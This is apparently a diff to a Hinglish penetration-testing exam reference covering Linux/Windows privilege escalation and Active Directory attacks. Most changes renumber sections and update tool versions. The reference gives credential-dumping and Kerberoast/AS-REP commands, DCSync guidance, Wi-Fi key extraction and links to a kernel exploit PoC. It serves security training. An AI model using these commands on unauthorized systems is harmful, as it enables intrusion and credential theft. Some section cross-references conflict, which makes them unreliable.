@@ -4461,7 +4461,7 @@ windowsExtra:[['Windows post-shell workflow','ref-13-0-v16-windows-post-shell-wo
 {id:'tools',title:'3. Automated pass — SAVE karo + PADHO',why:'Breadth ke liye automation use karo, phir saved output PADHO aur sirf concrete findings ko manual hypotheses banao. Result bhool gaye isliye dobara mat chalao.',
 linux:'tools',windows:'tools',
 linuxExtra:[['Automated enumeration','ref-12-12-automated-enumeration-run-then-manually-validate']],
-windowsExtra:[['Automated tools (pehla set)','ref-13-1-automated-tools-run-these-first']]},
+windowsExtra:[['Automated enumeration','ref-13-1-automated-tools-run-these-first']]},
 {id:'credentials',title:'4. Credentials / secrets dhundho',why:'History, SSH material, saved credentials, autologon/unattend data aur app configs aksar direct root/SYSTEM access ya stronger identity dete hain.',
 linux:'credentials',windows:'credentials',
 linuxExtra:[['SSH, credentials & secrets','ref-12-21-ssh-credentials-secrets']],
@@ -4469,7 +4469,7 @@ windowsExtra:[['DPAPI / credential stores','ref-13-6-dpapi-credential-stores'],[
 {id:'privilege',title:'5. Privilege mechanism — Linux: sudo · Windows: token privileges',why:'Linux: exact sudo rule. Windows: exact token privilege aur uska compatible primitive. Named privilege sirf ek lead hai jab tak uska primitive validate na ho.',
 linux:'sudo',windows:'privileges',
 linuxExtra:[['Sudo — configuration, escapes & CVEs','ref-12-13-sudo-configuration-escapes-cves']],
-windowsExtra:[['Token / Potato decision tree','ref-13-4-token-impersonation-potato-decision-tree'],['Potato attacks','ref-13-19-token-impersonation-potato-attacks'],['Sensitive privilege abuse','ref-13-20-sensitive-privilege-abuse'],['SeBackup / SeRestore','ref-13-11-sebackup-serestore-sensitive-file-access']]},
+windowsExtra:[['Token impersonation / Potato attacks','ref-13-4-token-impersonation-potato-decision-tree'],['Potato invocations','ref-13-19-token-impersonation-potato-attacks'],['Sensitive privilege abuse','ref-13-20-sensitive-privilege-abuse'],['SeBackup / SeRestore','ref-13-11-sebackup-serestore-sensitive-file-access']]},
 {id:'services',title:'6. SUID/caps (Linux) · Services (Windows)',why:'Linux: SUID/SGID/capabilities. Windows: services. Dono ko ek hi proof chahiye: privileged context + controllable object + reliable trigger.',
 linux:'suidcaps',windows:'services',
 linuxExtra:[['SUID / SGID binaries','ref-12-14-suid-sgid-binaries'],['Linux capabilities','ref-12-18-linux-capabilities']],
@@ -4485,7 +4485,7 @@ windowsExtra:[['Named pipes / IPC','ref-13-5-named-pipes-ipc']]},
 {id:'writable',title:'9. Writable / registry & config',why:'Sirf “writable” ko privesc mat samjho. Privileged caller, controllable object aur reliable trigger prove karo, phir sabse chhoti possible cheez badlo.',
 linux:'writable',windows:'registry',
 linuxExtra:[['Writable files, directories & ownership','ref-12-15-writable-files-directories-ownership'],['PATH hijacking','ref-12-17-path-hijacking'],['Wildcards, symlinks & TOCTOU','ref-12-26-wildcards-symlinks-toctou']],
-windowsExtra:[['Registry / ACL / file permissions','ref-13-10-registry-acl-file-permission-methodology'],['AlwaysInstallElevated / installer policy','ref-13-18-registry-alwaysinstallelevated'],['DLL hijacking','ref-13-21-dll-hijacking']]},
+windowsExtra:[['Registry / ACL / file permissions','ref-13-10-registry-acl-file-permission-methodology'],['AlwaysInstallElevated / installer policy','ref-13-18-registry-alwaysinstallelevated'],['DLL / COM hijacking','ref-13-21-dll-hijacking']]},
 {id:'platform',title:'10. Installed / custom apps & groups',why:'Non-default software, custom binaries, groups, containers aur mounts pehchano, phir CVE sochne se pehle exact version/config/permissions validate karo.',
 linux:'platform',windows:'software',
 linuxExtra:[['NFS / RPC / network filesystems','ref-12-20-nfs-rpc-network-filesystems'],['Containers, Docker, LXC & LXD','ref-12-25-containers-docker-lxc-lxd'],['Snap, AppArmor & security frameworks','ref-12-24-snap-apparmor-security-frameworks'],['Application / language / plugin hijacking','ref-12-27-application-language-plugin-hijacking']],
@@ -8532,7 +8532,7 @@ KIS PATH/COMMAND SE AAYA:
 LOCAL YA DOMAIN:
 KAHAN VALID HAI:
 ACCESS MILA:
-</code></pre><hr/><h2 id="ref-c4-post-shell-single-source">C4. MERE PAAS SHELL HAI — AB KYA?</h2><p>Unified <a href="#ref-post-shell-enumeration">Post-Shell Enumeration — Linux &amp; Windows</a> guide use karo. Isme dono operating systems ke liye detailed commands, checks aur branch order hai.</p><ul><li><a href="#ref-12-11-linux-privesc-situational-awareness-always-start-here">Linux: unified desk step 1 — situational awareness / baseline → enumerate → validate → privilege escalation</a></li><li><a href="#ref-13-0-v16-windows-post-shell-workflow">Windows: unified desk step 1 — post-shell workflow → baseline → enumerate → validate → privilege escalation</a></li></ul><p>Target-specific step tracking ke liye unified <strong>PrivEsc — One Place</strong> desk kholo (06-privilege-escalation.html, §12 — 12-step index; Linux steps 12.x, Windows steps 13.x). Purane alag Linux / Windows desks 6 Dec 2026 ko hataye gaye; unified desk hi ekmatra privesc desk hai. Naya user, token ya privilege level milne ke baad sambandhit post-shell checks dohrao.</p><hr/><h2 id="ref-c5-i-have-a-windows-shell-what-now">C5. MERE PAAS WINDOWS SHELL HAI — AB KYA?</h2><p>Search karo: <code>[WIN:SHELL]</code></p><p>Windows shell privilege escalation nahi hai — ye Windows post-shell workflow ki shuruaat hai. Unified PrivEsc desk (06-privilege-escalation.html, §13.0) me <a href="#ref-13-0-v16-windows-post-shell-workflow">Windows 13.0 — Windows post-shell workflow</a> ka paalan karo:</p><pre class="ref-code"><code class="language-text">WINDOWS SHELL
+</code></pre><hr/><h2 id="ref-c4-post-shell-single-source">C4. MERE PAAS SHELL HAI — AB KYA?</h2><p>Unified <a href="#ref-post-shell-enumeration">Post-Shell Enumeration — Linux &amp; Windows</a> guide use karo. Isme dono operating systems ke liye detailed commands, checks aur branch order hai.</p><ul><li><a href="#ref-12-11-linux-privesc-situational-awareness-always-start-here">Linux: unified desk step 1 — situational awareness / baseline → enumerate → validate → privilege escalation</a></li><li><a href="#ref-13-0-v16-windows-post-shell-workflow">Windows: unified desk step 1 — post-shell workflow → baseline → enumerate → validate → privilege escalation</a></li></ul><p>Target-specific step tracking ke liye unified <strong>PrivEsc — One Place</strong> desk kholo (06-privilege-escalation.html, §12 — 12-step index; Linux steps 12.x, Windows steps 13.x). Purane alag Linux / Windows desks 6 Dec 2026 ko hataye gaye; unified desk hi ekmatra privesc desk hai. Naya user, token ya privilege level milne ke baad sambandhit post-shell checks dohrao.</p><hr/><h2 id="ref-c5-i-have-a-windows-shell-what-now">C5. MERE PAAS WINDOWS SHELL HAI — AB KYA?</h2><p>Search karo: <code>[WIN:SHELL]</code></p><p>Windows shell privilege escalation nahi hai — ye Windows post-shell workflow ki shuruaat hai. Unified PrivEsc desk (06-privilege-escalation.html, §13.1) me <a href="#ref-13-0-v16-windows-post-shell-workflow">Windows 13.1 — Windows post-shell workflow</a> ka paalan karo:</p><pre class="ref-code"><code class="language-text">WINDOWS SHELL
   ↓
 1. Stable karo — whoami / privileges confirm karo, stable session lo (raw reverse shell se behtar Evil-WinRM)
   ↓
@@ -8543,7 +8543,7 @@ ACCESS MILA:
 4. Validate karo — har finding par action lene se pehle ek pakka check chahiye
   ↓
 5. Escalate karo — sirf validated raaste se, phir naye privilege level par phir enumerate karo
-</code></pre><p>Agar shell low-privilege CMD session hai, to exploits chalana shuru mat karo. Pehle Windows 13.0 baseline chalao — zyadatar Windows privesc raaste enumeration me milte hain, exploit chunne me nahi.</p><hr/><h2 id="ref-c6-i-have-domain-credentials-what-now">C6. MERE PAAS DOMAIN CREDENTIALS HAIN — AB KYA?</h2><p>Search karo: <code>[AD:FLOW]</code></p><pre class="ref-code"><code class="language-text">DOMAIN CREDS
+</code></pre><p>Agar shell low-privilege CMD session hai, to exploits chalana shuru mat karo. Pehle Windows 13.1 baseline chalao — zyadatar Windows privesc raaste enumeration me milte hain, exploit chunne me nahi.</p><hr/><h2 id="ref-c6-i-have-domain-credentials-what-now">C6. MERE PAAS DOMAIN CREDENTIALS HAIN — AB KYA?</h2><p>Search karo: <code>[AD:FLOW]</code></p><pre class="ref-code"><code class="language-text">DOMAIN CREDS
    ↓
 DC + DNS + DOMAIN + TIME sahi hain?
    ↓
@@ -8842,11 +8842,11 @@ BINA ADMIN SIGNAL KE AUTH SAFAL
 [WIN:SERVICE]
 [WIN:TASK]
 [WIN:SEIMPERSONATE]
-[WIN:PIPE]   # 06 §13.5
+[WIN:PIPE]   # 06 §13.13
 [WIN:DPAPI]
 [WIN:PRIV]
-[WIN:LAPS]   # 06 §13.8
-[WIN:DLL]   # 06 §13.9
+[WIN:LAPS]   # 06 §13.9
+[WIN:DLL]   # 06 §13.10
 [WIN:REGISTRY]
 [WIN:BACKUP]
 [WIN:KERNEL]
@@ -12636,7 +12636,7 @@ Maujooda user
 Maujooda user
   └─ USER_A par GenericWrite
        └─ dekho ki koi khaas writable attribute valid agla step deta hai ya nahi
-</code></pre><h3>Evidence checklist</h3><ul><li>[ ] Exact current principal aur uski effective nested group memberships</li><li>[ ] Exact BloodHound edge(s), direction aur target object</li><li>[ ] Permission inherited hai ya directly assigned</li><li>[ ] Zaroori protocol, authentication context aur target reachability</li><li>[ ] Mutation se pehle maujooda ACL/value ka backup liya gaya</li><li>[ ] Milne wali identity/permission alag se verify ki gayi</li><li>[ ] Temporary changes wapas rakhe gaye aur graph dobara collect kiya gaya</li></ul><div class="ref-note"><strong>DCSync gate:</strong> ummeed bhare naam wale group ki membership replication rights ka saboot nahi hai. Targeted DCSync operation par sochne se pehle domain naming context par effective <code>DS-Replication-Get-Changes</code> aur <code>DS-Replication-Get-Changes-All</code> rights verify karo. Replication rights tab tak grant ya exercise mat karo jab tak exact path aur current exam rules use justified na karein.</div></details><details id="ref-9-6a-v16-impacket-013-ad-helpers"><summary>⚙ 9.6A Impacket 0.13 AD Helpers — ACL, Owner, LAPS, Computers, dMSA</summary><p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> Impacket 0.13.1 ne helpers jode/mazboot kiye jo seedha aam BloodHound findings par map hote hain. Apne installed <code>-h</code> output ko syntax authority maano.</p><h3>WriteDACL / DACL inspection</h3><pre class="ref-code"><code class="language-bash"># Pehle exact target DACL padho
+</code></pre><h3>Evidence checklist</h3><ul><li>[ ] Exact current principal aur uski effective nested group memberships</li><li>[ ] Exact BloodHound edge(s), direction aur target object</li><li>[ ] Permission inherited hai ya directly assigned</li><li>[ ] Zaroori protocol, authentication context aur target reachability</li><li>[ ] Mutation se pehle maujooda ACL/value ka backup liya gaya</li><li>[ ] Milne wali identity/permission alag se verify ki gayi</li><li>[ ] Temporary changes wapas rakhe gaye aur graph dobara collect kiya gaya</li></ul><div class="ref-note"><strong>DCSync gate:</strong> ummeed bhare naam wale group ki membership replication rights ka saboot nahi hai. Targeted DCSync operation par sochne se pehle domain naming context par effective <code>DS-Replication-Get-Changes</code> aur <code>DS-Replication-Get-Changes-All</code> rights verify karo. Replication rights tab tak grant ya exercise mat karo jab tak exact path aur current exam rules use justified na karein.</div></details><details id="ref-9-6a-v16-impacket-013-ad-helpers"><summary>⚙ 9.6A Impacket 0.13 AD Helpers — ACL, Owner, LAPS, Computers, dMSA</summary><p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> Impacket 0.13.2 ne helpers jode/mazboot kiye jo seedha aam BloodHound findings par map hote hain. Apne installed <code>-h</code> output ko syntax authority maano.</p><h3>WriteDACL / DACL inspection</h3><pre class="ref-code"><code class="language-bash"># Pehle exact target DACL padho
 impacket-dacledit -action read -target 'TARGET' -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"  # password prompt aayega
 
 # State badalne wali abuse se pehle backup lo
@@ -12665,7 +12665,7 @@ impacket-GetLAPSPassword "$DOMAIN/$AUTH_USER" -dc-ip $DC_IP -computer 'HOSTNAME$
 # SEARCH action se shuru karo taaki woh OUs pehchaan sako jahan current principal ke paas zaroori permissions hain:
 # Pehle OUs list karo, phir SEARCH ko us ek OU tak scope karo jahan tumhare paas rights hain:
 #   impacket-badsuccessor -action SEARCH -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"  # listing se OU scope jodo; pehle installed -h se action naam/syntax confirm karo
-# Add/modify/delete par sirf tab socho jab tum exact permission, target OU, resulting identity aur rollback bata sako.</code></pre><p><strong>BloodHound translation:</strong> edge → exact object → exact ACE/attribute → read/backup → minimum change → milne wala access validate karo → rollback surakshit rakho.</p><h3>0.13.1 ke exam-relevant changes</h3><ul><li><strong>AES-first Kerberoasting:</strong> <code>GetUserSPNs.py</code> ab expose karta hai <code>-no-rc4</code>. Ise sirf tab use karo jab aam request RC4 disabled hone ki wajah se fail ho; installed <code>-h</code> hi authoritative rehta hai.</li><li><strong>SMB client:</strong> current <code>impacket-smbclient</code> listings, DFS handling aur recursive <code>rget</code> ko behtar banata hai. Pehle list karo aur sirf objective ke liye zaroori files download karo.</li><li><strong>Directory operations:</strong> 0.13.1 mein ACL/owner lookup fixes, current Windows behavior ke liye updated key-credential handling aur BadSuccessor false negatives ke fixes shamil hain.</li><li><strong>DPAPI/SCCM:</strong> naya <code>impacket-dpapidump</code> ek privileged, late-stage remote collection option hai—initial enumeration nahi.</li></ul><pre class="ref-code"><code class="language-bash"># Pehle ordinary request; AES/no-RC4 fallback sirf jab environment use maange
+# Add/modify/delete par sirf tab socho jab tum exact permission, target OU, resulting identity aur rollback bata sako.</code></pre><p><strong>BloodHound translation:</strong> edge → exact object → exact ACE/attribute → read/backup → minimum change → milne wala access validate karo → rollback surakshit rakho.</p><h3>0.13.2 ke exam-relevant changes</h3><ul><li><strong>AES-first Kerberoasting:</strong> <code>GetUserSPNs.py</code> ab expose karta hai <code>-no-rc4</code>. Ise sirf tab use karo jab aam request RC4 disabled hone ki wajah se fail ho; installed <code>-h</code> hi authoritative rehta hai.</li><li><strong>SMB client:</strong> current <code>impacket-smbclient</code> listings, DFS handling aur recursive <code>rget</code> ko behtar banata hai. Pehle list karo aur sirf objective ke liye zaroori files download karo.</li><li><strong>Directory operations:</strong> 0.13.2 mein ACL/owner lookup fixes, current Windows behavior ke liye updated key-credential handling aur BadSuccessor false negatives ke fixes shamil hain.</li><li><strong>DPAPI/SCCM:</strong> naya <code>impacket-dpapidump</code> ek privileged, late-stage remote collection option hai—initial enumeration nahi.</li></ul><pre class="ref-code"><code class="language-bash"># Pehle ordinary request; AES/no-RC4 fallback sirf jab environment use maange
 impacket-GetUserSPNs "$DOMAIN/$USER" -dc-ip "$DC_IP" -request -outputfile kerberoast.txt  # password prompt aayega
 impacket-GetUserSPNs "$DOMAIN/$USER" -dc-ip "$DC_IP" -request -no-rc4 -outputfile kerberoast-aes.txt  # password prompt aayega
 
@@ -12952,7 +12952,7 @@ FOOTHOLD
 2. Saaf dikhte writable/upload/file-read/command primitives
 3. Exact version se match karta known exploit, prerequisites ke saath
 4. Complex ya unstable exploit chain
-</code></pre><h3>Linux shell ke baad pehle 5 minute</h3><p>12.11 dekho (Linux situational awareness — HAMESHA YAHIN SE SHURU KARO) — <code>id</code> / <code>sudo -l</code> / SUID / capability checks wahin hain aur yahan dobara nahi diye gaye, taaki dono copies alag-alag na ho jaayein. Phir turant <code>pspy</code>/LinPEAS parallel mein shuru karo, saath mein cron/systemd, credentials, writable services/scripts aur internal listeners manually check karte hue.</p><h3>Windows shell ke baad pehle 5 minute</h3><p>13.0 (Windows post-shell workflow) aur 13.1 dekho — <code>whoami /all</code> / <code>whoami /priv</code> / <code>schtasks</code> / <code>sc query</code> checks wahin hain aur yahan dobara nahi diye gaye.</p><p>PrivescCheck ke liye neeche wala report command chalao, phir munasib ho to WinPEAS/Seatbelt chalao aur <strong>output dhyaan se padho</strong>.</p><pre class="ref-code"><code class="language-powershell">powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PrivescCheck.ps1; Invoke-PrivescCheck -Report TXT,HTML }"</code></pre><p>Haal ke 2026 pass feedback mein baar-baar woh time barbaad hone ki baat aayi hai jo tools chalane lekin unke results nazarandaaz karne se hota hai.</p><h3>"Kitchen sink" ka matlab random NAHI hai</h3><p>Automated enumeration tabhi kaam ka hai jab aapke paas baseline ho. Ek chhoti shortlist rakho:</p><pre class="ref-code"><code class="language-text">ZYAADA BHAROSA / BEECH KA BHAROSA
+</code></pre><h3>Linux shell ke baad pehle 5 minute</h3><p>12.11 dekho (Linux situational awareness — HAMESHA YAHIN SE SHURU KARO) — <code>id</code> / <code>sudo -l</code> / SUID / capability checks wahin hain aur yahan dobara nahi diye gaye, taaki dono copies alag-alag na ho jaayein. Phir turant <code>pspy</code>/LinPEAS parallel mein shuru karo, saath mein cron/systemd, credentials, writable services/scripts aur internal listeners manually check karte hue.</p><h3>Windows shell ke baad pehle 5 minute</h3><p>13.1 (Windows post-shell workflow) aur 13.2 dekho — <code>whoami /all</code> / <code>whoami /priv</code> / <code>schtasks</code> / <code>sc query</code> checks wahin hain aur yahan dobara nahi diye gaye.</p><p>PrivescCheck ke liye neeche wala report command chalao, phir munasib ho to WinPEAS/Seatbelt chalao aur <strong>output dhyaan se padho</strong>.</p><pre class="ref-code"><code class="language-powershell">powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PrivescCheck.ps1; Invoke-PrivescCheck -Report TXT,HTML }"</code></pre><p>Haal ke 2026 pass feedback mein baar-baar woh time barbaad hone ki baat aayi hai jo tools chalane lekin unke results nazarandaaz karne se hota hai.</p><h3>"Kitchen sink" ka matlab random NAHI hai</h3><p>Automated enumeration tabhi kaam ka hai jab aapke paas baseline ho. Ek chhoti shortlist rakho:</p><pre class="ref-code"><code class="language-text">ZYAADA BHAROSA / BEECH KA BHAROSA
 KAM BHAROSA / PARK KIYA HUA
 </code></pre><p>Pehle high-confidence paths par kaam karo.</p></details><h2 id="ref-ad-cheat-sheet">AD CHEAT SHEET — SANKSHIPT (SINGLE FILE ME INLINED)</h2><blockquote><p><strong>Ye kya hai:</strong> sankshipt AD reference jo <code>index.html</code> ke andar aata hai. Isme 12 winning steps, 14 BloodHound edge plans, Kerberoast/AS-REP, credential routes, 8 Rubeus routes, LAPS/gMSA/DCSync aur rollback — short form me, AD hub aur edge planner ke exact commands ke saath, cover hote hain.</p><p><strong>Single file me ye bhi hai:</strong> do poore AD reference pages — BloodHound ACL abuse, saare edges (<code>src/content/30-active-directory/bloodhound-acl-abuse-all-edges.html</code>, 538,761 bytes) aur AD commands quick reference (<code>src/content/30-active-directory/ad-commands-quick-reference.html</code>, 137,545 bytes) — <code>index.html</code> me inlined hain (6 Dec 2026), isliye akela <code>index.html</code> download bina kisi extra folder ke unhe rakhta hai. Unki detail (har edge ka prereq/read/action/verify/rollback text, poore command builders) wahi aur <code>04-active-directory.html</code> me rehti hai. Agar ye sheet aur poora page alag baat kahein, to poora page sahi maano.</p></blockquote><details id="ref-ad-cheat-winning-line" open><summary>AD jeetne ka raasta — 12 steps</summary><ol><li><b>Context:</b> DC / DNS / time / scope ki baseline. Jab tak ye sahi nahi, Kerberos errors ka koi matlab nahi.</li><li><b>Authenticate:</b> shuruaati identity (diya gaya password, hash, ticket, anonymous) prove karo — ek baar, spray mat karo.</li><li><b>Visibility:</b> shares, users, groups, pahunche ja sakne wale member hosts. Authenticated [+] ka matlab admin nahi hai.</li><li><b>Kerberos:</b> targeted Kerberoast / AS-REP sirf mile hue candidates ke liye. PREAUTH_REQUIRED roastable nahi hai.</li><li><b>Graph:</b> BloodHound apni asal identity ke under collect karo; apne controlled principal se shuru karo, har outgoing edge ko manually validate karo.</li><li><b>AD CS:</b> sirf jab CA/template maujood ho. ESC label tab tak sirf ek andaza hai jab tak CA, template aur enrollment rights prove na ho jayein.</li><li><b>Control:</b> asal ACL/group/object control prove karo — source principal, target object, exact right, wapas lene layak plan.</li><li><b>Material:</b> credential material → ek sahi wajah wala protocol. Password, hash, ccache, certificate aur key ek dusre ki jagah nahi chalte.</li><li><b>Edge:</b> EK validated edge chalao; pehle ki sthiti save karo, result prove karo, roll back karo.</li><li><b>Member:</b> ek member-host shell ya admin access prove karo. SMB bind shell nahi hota.</li><li><b>Pivot:</b> nayi identity/shell → local privesc → graph dobara collect karo.</li><li><b>Finish:</b> domain objective → proof pakka karo → reproduction record karo.</li></ol></details><details id="ref-ad-cheat-edges"><summary>BloodHound edge plans — 14, ek baar me ek validated edge</summary><table><thead><tr><th>Edge</th><th>Target</th><th>Risk</th><th>Niyam</th></tr></thead><tbody><tr><td>GenericAll / GenericWrite → user</td><td>User</td><td>madhyam</td><td>Sabse kam tod-phod wala, wapas lene layak branch chuno jiske prerequisites tum prove kar sako.</td></tr><tr><td>WriteSPN → user</td><td>User</td><td>madhyam</td><td>Ek SPN add karo, ek TGS maango, wahi exact SPN hatao. Offline crack karo.</td></tr><tr><td>AddMember → group</td><td>Group</td><td>madhyam</td><td>Sirf controlled principal ko add karo, access prove karo, wahi ek membership hatao.</td></tr><tr><td>ForceChangePassword → user</td><td>User</td><td><b>zyada — KOI SAFE GENERIC ROLLBACK NAHI</b></td><td>Sirf jab koi surakshit branch na ho aur identity zaroori ho. Purana password pata nahi = restore nahi kar sakte.</td></tr><tr><td>WriteDacl → object</td><td>Koi bhi object</td><td>zyada</td><td>Pehle poora DACL backup karo; ek minimum right do; save kiya descriptor restore karo.</td></tr><tr><td>WriteOwner → object</td><td>Koi bhi object</td><td>zyada</td><td>Pehle original owner record karo. Sirf ownership se aage kuch nahi milta.</td></tr><tr><td>AddKeyCredentialLink (Shadow Creds)</td><td>User/computer</td><td>madhyam</td><td>Sirf exact-device workflow; pehle ki sthiti <code>certipy shadow list</code> se save karo. Saari keys kabhi clear mat karo.</td></tr><tr><td>AllowedToAct / RBCD → computer</td><td>Computer</td><td>zyada</td><td>SPN wala controlled service account chahiye. Flush kabhi use mat karo.</td></tr><tr><td>AdminTo → computer</td><td>Computer</td><td>kam</td><td>Graph me local admin prove karta hai; chalane ke liye ab bhi reachability aur kaam karta token chahiye.</td></tr><tr><td>CanPSRemote → computer</td><td>Computer</td><td>kam</td><td>TCP 5985/5986 chahiye. Elevated token ki guarantee nahi deta.</td></tr><tr><td>CanRDP → computer</td><td>Computer</td><td>kam</td><td>TCP 3389 chahiye; NLA aur policy ab bhi session rok sakte hain.</td></tr><tr><td>ReadLAPSPassword → computer</td><td>Computer</td><td>madhyam</td><td>Sirf local credential — use exact computer object/host se jodo.</td></tr><tr><td>ReadGMSAPassword → gMSA</td><td>gMSA</td><td>madhyam</td><td>Exact gMSA aur ek host/service relationship pakki karo jo use kaam ka banaye.</td></tr><tr><td>DCSync → domain</td><td>Domain</td><td>madhyam</td><td>GetChanges + GetChangesAll chahiye. Pehle ek zaroori account dump karo (<code>-just-dc-user</code>), poora domain pehle kabhi nahi.</td></tr></tbody></table><p>Har plan ka poora prereq / read / action / verify / rollback text: AD detailed desk me BloodHound edge planner (AD hub ke steps 7 aur 9 usse link karte hain) aur BloodHound ACL reference page.</p></details><details id="ref-ad-cheat-kerberos"><summary>Kerberoast / AS-REP</summary><pre>impacket-GetNPUsers $DOMAIN/ -usersfile loot/valid-users.txt -no-pass -request -outputfile asrep_hashes.txt
 Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt
@@ -13173,7 +13173,7 @@ sekurlsa::dpapi
 # ── WIRELESS PASSWORDS ──
 netsh wlan show profiles
 netsh wlan show profile name="&lt;profile-from-the-list-above&gt;" key=clear    # cleartext key! — SSID profile ka naam nahi hai
-</code></pre></details><hr/><span id="ref-c4-i-have-a-linux-shell-what-now"></span><h2 id="ref-12-privilege-escalation-linux-every-vector">12. PRIVILEGE ESCALATION --- LINUX (HAR VECTOR)</h2><div class="privescUnifiedIndex"><!-- #847: index mirrors privesc-unified.js MAP; update together. --><p><b>Privilege Escalation — Ek Hi Jagah: unified index.</b> Unified desk me Linux (12.x) aur Windows (13.x) dono me wahi 12 steps, usi order me hain. Pehle apna step chuno, phir apna OS. Neeche wale detailed sections waise ke waise hain. Windows-only checks (Potato/token, DPAPI, named pipes, LAPS, DLL hijack, SeBackup) aur Linux-only checks (sudo, SUID/caps, cron/systemd, containers, NFS) unified desk ke har step ke andar linked hain.</p><table><tr><th>Step</th><th>Linux (12.x)</th><th>Windows (13.x)</th></tr><tr><td>1. Baseline (shuruaati jaankari)</td><td><button type="button" onclick="openRef('ref-12-11-linux-privesc-situational-awareness-always-start-here')">12.11 Situational awareness — yahan se shuru karo →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.0 Windows post-shell workflow →</button></td></tr><tr><td>2. Filesystem / software triage</td><td><button type="button" onclick="openRef('ref-12-31-linux-practical-attack-trees-finding-validation-path')">12.31 Linux attack trees →</button></td><td><button type="button" onclick="openRef('ref-13-0-filesystem-triage')">13.0 Fast filesystem triage →</button></td></tr><tr><td>3. Automated pass — SAVE KARO + PADHO</td><td><button type="button" onclick="openRef('ref-12-12-automated-enumeration-run-then-manually-validate')">12.12 Automated enumeration →</button></td><td><button type="button" onclick="openRef('ref-13-1-automated-tools-run-these-first')">13.1 Automated tools — ye pehle chalao →</button></td></tr><tr><td>4. Credentials / secrets</td><td><button type="button" onclick="openRef('ref-12-21-ssh-credentials-secrets')">12.21 SSH, credentials &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-6-dpapi-credential-stores')">13.6 DPAPI / credential stores →</button></td></tr><tr><td>5. Privilege mechanism</td><td><button type="button" onclick="openRef('ref-12-13-sudo-configuration-escapes-cves')">12.13 Sudo — configuration, escapes &amp; CVEs →</button></td><td><button type="button" onclick="openRef('ref-13-4-token-impersonation-potato-decision-tree')">13.4 Token / Potato decision tree →</button></td></tr><tr><td>6. SUID / services &amp; permissions</td><td><button type="button" onclick="openRef('ref-12-14-suid-sgid-binaries')">12.14 SUID / SGID binaries →</button></td><td><button type="button" onclick="openRef('ref-13-2-services-acl-binary-registry-path')">13.2 Services — ACL + binary + registry + path →</button></td></tr><tr><td>7. Scheduled execution</td><td><button type="button" onclick="openRef('ref-12-16-cron-timers-scheduled-jobs')">12.16 Cron, timers &amp; scheduled jobs →</button></td><td><button type="button" onclick="openRef('ref-13-3-scheduled-tasks-autoruns')">13.3 Scheduled tasks &amp; autoruns →</button></td></tr><tr><td>8. Processes / listeners</td><td><button type="button" onclick="openRef('ref-12-22-processes-proc-ipc-secrets-in-memory')">12.22 Processes, /proc, IPC &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-5-named-pipes-ipc')">13.5 Named pipes / IPC →</button></td></tr><tr><td>9. Writable / registry &amp; config</td><td><button type="button" onclick="openRef('ref-12-15-writable-files-directories-ownership')">12.15 Writable files &amp; ownership →</button></td><td><button type="button" onclick="openRef('ref-13-10-registry-acl-file-permission-methodology')">13.10 Registry / ACL / file permissions →</button></td></tr><tr><td>10. Installed / custom apps &amp; groups</td><td><button type="button" onclick="openRef('ref-12-20-nfs-rpc-network-filesystems')">12.20 NFS →</button> <button type="button" onclick="openRef('ref-12-25-containers-docker-lxc-lxd')">12.25 Containers →</button> <button type="button" onclick="openRef('ref-12-24-snap-apparmor-security-frameworks')">12.24 Snap →</button> <button type="button" onclick="openRef('ref-12-27-application-language-plugin-hijacking')">12.27 App hijack →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.0 Installed / custom applications →</button></td></tr><tr><td>11. Context badle to dobara enumeration</td><td><button type="button" onclick="openRef('ref-10-2-linux-internal-enumeration-advanced')">10.2 Linux internal enumeration — advanced →</button></td><td><button type="button" onclick="openRef('ref-13-14-windows-privesc-decision-tree')">13.14 Windows privesc decision tree →</button></td></tr><tr><td>12. Kernel / driver / CVE SABSE AAKHIR ME</td><td><button type="button" onclick="openRef('ref-12-28-kernel-driver-package-cve-triage')">12.28 Kernel / driver / package CVE triage →</button></td><td><button type="button" onclick="openRef('ref-13-12-kernel-driver-cve-triage')">13.12 Kernel / driver CVE triage →</button></td></tr></table></div><details id="ref-12-1-copy-fail-cve-2026-31431"><summary>⚠ 12.1 Copy Fail --- CVE-2026-31431</summary><ul><li>Theori PoC: <a data-pre-exam-only href="https://github.com/theori-io/copy-fail-CVE-2026-31431" target="_blank" rel="noopener noreferrer">https://github.com/theori-io/copy-fail-CVE-2026-31431 ↗</a></li><li>Alternate Python PoC: <a data-pre-exam-only href="https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py" target="_blank" rel="noopener noreferrer">https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py ↗</a></li></ul><p>Linux kernel local privilege escalation research/PoCs. Exact kernel/distro build aur prerequisites verify karo.</p><p><b>UNVERIFIED / sirf triage ke liye — use se pehle verify karo.</b> Affected (PoC repos ke hisab se): 4.14 se kernels; fixed in 5.10.254 / 5.15.204 / 6.1.170 / 6.6.137 / 6.12.85 — use se pehle target distro ke liye exact fixed kernel NVD se confirm karo. Pehle check karo: <code>uname -r; lsmod | grep algif_aead</code> (ye <code>AF_ALG</code>/<code>algif_aead</code> path ek prerequisite hai). <code>danielino</code> fork Theori PoC ke muqable unverified hai — use unverified hi maano.</p><pre class="ref-code"><code class="language-bash"># Is file me koi verified runnable invocation record nahi hai — sirf version
